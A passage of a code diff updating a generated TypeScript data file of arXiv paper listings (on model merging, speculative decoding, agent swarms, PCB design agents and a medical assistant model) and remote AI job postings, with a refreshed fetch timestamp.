-    "summary": "Does weight averaging of fine-tuned language models genuinely combine each parent's specialized knowledge, or does it preserve shared capabilities while quietly erasing branch-exclusive facts? We investigate this retention asymmetry, where flat loss barriers and strong overall scores mask selective forgetting: a merged Llama-3-8B checkpoint beats both parents on aggregate candidate-strip accuracy while losing 33-49% of parent-exclusive items. We introduce MergeWorld, a controlled environment with exact fact-level provenance, paired with controlled OLMo-2-1B interventions and five 1.5B-8B fine-tuned merges. Across controlled and real merges, we uncover pervasive Silent Exclusive-Fact Loss: equal-weight averaging retains only 29-47% of branch-exclusive facts in MergeWorld, a selective drop t",
-    "link": "http://arxiv.org/abs/2612.30467v1",
-    "publishedAt": "2026-12-18",
-    "categories": [
-      "cs.LG"
-    ]
-  },
-  {
-    "id": "arxiv-2612.30455v1",
-    "title": "Beyond Codebook Uniformity: Triplet-Level Metrics and Triplet-Driven Semantic IDs for Generative Retrieval",
-    "authors": [
-      "Xiang Tan",
-      "Dongliang Liao",
-      "Junwu Du",
-      "Haijun Wu",
-      "Run He",
-      "Shuquan Man",
-      "Ziqian Zeng",
-      "Huiping Zhuang"
-    ],
-    "summary": "Generative retrieval replaces item IDs with Semantic IDs(SIDs) decoded autoregressively by a sequence model. Playing the role of tokenizer, the codebook largely determines the quality of generative retrieval. Existing codebook metrics, however, only characterize the global uniformity of code usage and do not reveal whether an individual SID correctly represents its item or separates it from others. To address this problem, we propose two metrics and a matching training objective. Firstly we build a query-centered triplet dataset (q, a, p, n) from large-scale user behavior. On top of this dataset we define Overlap, a prefix-based distance between two SIDs, and Pairwise Overlap Ranking (POR), the fraction of triplets where a codebook places the positive closer to the anchor than the hard neg",
-    "link": "http://arxiv.org/abs/2612.30455v1",
+    "summary": "Autoregressive decoding generates one token at a time, limiting the speed of language model inference. In speculative decoding, a smaller model drafts tokens, and the target model verifies them in parallel. Acceptance and correction rules preserve the target distribution. In multi-candidate speculative decoding, the draft model independently samples a group of candidates for the next token, and accepting any one of them lets decoding continue along its draft branch. We aim to maximize the probability that at least one candidate in this group is accepted when the verifier must decide on each candidate before inspecting the next. Considering all candidates jointly can require solving a multidimensional convex optimization problem at each new prefix, eroding the gains from accepting more toke",
+    "link": "http://arxiv.org/abs/2612.31275v1",
     "publishedAt": "2026-12-18",
     "categories": [
       "cs.AI"
     ]
   },
   {
-    "id": "arxiv-2612.30445v1",
-    "title": "RIGI-1: Hill-Climbing Medicine",
+    "id": "arxiv-2612.31265v1",
+    "title": "Decentralized Agent Swarms: How Do Agents Communicate and Coordinate?",
     "authors": [
-      "Saikiran Akkapaka",
-      "Elias Baumann",
-      "Bogdan Danciu",
-      "Imant Daunhawer",
-      "Joost van Doorn",
-      "Alice Driessen",
-      "Nils Eckstein",
-      "Jonas Erb",
-      "Tomas Feith",
-      "Max Feucht",
-      "Zsombor Fülöp",
-      "Ioannis Gatopoulos",
-      "Polytimianna Gkotsi",
-      "Vansh Gupta",
-      "Nicolas Känzig",
-      "Pei Li",
-      "Emil Malmsten",
-      "Eric Marcus",
-      "Josef Nagelschmidt",
-      "Louis Niederlöhner",
-      "Leon Peric",
-      "Moritz Platscher",
-      "John Rahmon",
-      "Daan Schouten",
-      "Gijs Smit",
-      "Marie Stettler",
-      "Martynas Subonis",
-      "Fei Tang",
-      "Kiril Vasilev",
-      "Steffen Wolf"
+      "Haizhou Shi",
+      "Srijan Bansal",
+      "Zeyu Liu",
+      "Shrey Pandit",
+      "Yiran Zhao",
+      "Yang Li",
+      "Jiayu Wang",
+      "Shafiq Joty",
+      "Semih Yavuz"
     ],
-    "summary": "We present RIGI-1, a 122B-parameter assistant for healthcare professionals that rivals frontier models. Across nine medical benchmarks, seven of them public, RIGI-1 scores 72.9 on average, up from 64.4 for its base model, Qwen3.5-122B, and within 1.4 points of GPT-6.1 Sol, the highest-scoring model in our evaluation. RIGI-1 has the highest mean score among the open-weight medical models we evaluate, including one several times its size. On MEDEC, NOHARM, AgentClinic and SCT-Public, it scores highest of all models evaluated. Its estimated serving cost per token is about one-fifteenth of the API price for GPT-6.1 Sol. To obtain a reliable training signal for the complex, open-ended work of healthcare professionals, we develop a pipeline that turns simulated patient records, clinical guidelin",
-    "link": "http://arxiv.org/abs/2612.30445v1",
+    "summary": "Agent swarms promise to scale inference-time compute through parallel exploration, mutual verification, and cumulative collaboration. Yet it remains unclear when swarms outperform individual agents, and which design choices enable effective collaboration. We systematically disentangle communication, workspace, and integration mechanisms across swarms of up to eight coding agents, two frontier and two open-weight models, five benchmarks, and two harnesses. We find that increased parallel activity does not necessarily translate into cumulative progress. Agents concurrently verify peers' work in fewer than 9% of tasks and produce competing file versions in up to 77%, yet build on the winning version in at most 21% of cases. Swarm gains depend on task headroom beyond a single worker: eight wor",
+    "link": "http://arxiv.org/abs/2612.31265v1",
     "publishedAt": "2026-12-18",
     "categories": [
-      "cs.CL",
+      "cs.AI",
+      "cs.LG",
+      "cs.MA"
+    ]
+  },
+  {
+    "id": "arxiv-2612.31262v1",
+    "title": "PrimePCB: Can Autonomous Agents Achieve Physical Design Closure for Circuit Boards?",
+    "authors": [
+      "Shangxu Ren",
+      "Qiguang Chen",
+      "Yao Lai",
+      "Jinhao Liu",
+      "Liangbo Lei",
+      "Ethan Qin",
+      "Carl Che",
+      "Fanqing Meng",
+      "Mengkang Hu"
+    ],
+    "summary": "While autonomous agents increasingly master software code and symbolic reasoning, synthesizing physical hardware remains an uncrossed chasm. Real-world printed circuit boards (PCBs) require agents to jointly navigate discrete spatial placement and continuous topological routing under unforgiving multi-physics constraints; yet prior benchmarks freeze components at human coordinates or evaluate 2D routing in isolation, obscuring how spatial layouts dictate pin escape, dynamic signal return, and 3-D packaging. To bridge this gap, we present PrimePCB, a benchmark derived from real-world open hardware that challenges agents to place and route unrouted, scrambled boards from scratch under strict conjunctive acceptance across four pillars: manufacturing (Builds), dynamic electrical SPICE (Works),",
+    "link": "http://arxiv.org/abs/2612.31262v1",
+    "publishedAt": "2026-12-18",
+    "categories": [
       "cs.AI"
     ]
   }
 ];
 
 export const generatedJobs: JobPosting[] = [
+  {
+    "id": "job-remoteok-1139332",
+    "title": "Senior Manager, Product Design - AI",
+    "company": "Buildertrend",
+    "category": "hybrid_ai",
+    "responsibilities": [
+      "Agents will take on more of the work of running a construction business (draft"
+    ],
+    "skills": [
+      "RAG",
+      "Agent",
+      "AWS"
+    ],
+    "location": "US Only",
+    "source": "company_career",
+    "sourceUrl": "https://remoteOK.com/remote-jobs/remote-senior-manager-product-design-ai-buildertrend-1139332",
+    "postedAt": "2026-12-20",
+    "isNew": true
+  },
+  {
+    "id": "job-remoteok-1139321",
+    "title": "Procurement Excellence and AI Lead",
+    "company": "Zoom",
+    "category": "hybrid_ai",
+    "responsibilities": [
+      "What You Can Expect As the Procurement Excellence and AI Enablement Lead for Strategic Sourcing and Procurement, reporting to the Head of Strategic Sourcing and"
+    ],
+    "skills": [
+      "RAG"
+    ],
+    "location": "US Only",
+    "source": "company_career",
+    "sourceUrl": "https://remoteOK.com/remote-jobs/remote-procurement-excellence-and-ai-lead-zoom-1139321",
+    "postedAt": "2026-12-20",
+    "isNew": true
+  },
   {
     "id": "job-remoteok-1139294",
     "title": "Staff Backend Engineer (Python), AI Platform: Evaluations",
@@ -1024,4 +1038,4 @@ export const generatedJobs: JobPosting[] = [
   }
 ];
 
-export const dataFetchedAt = '2026-12-21T03:50:14.445Z';
+export const dataFetchedAt = '2026-12-21T14:07:38.716Z';
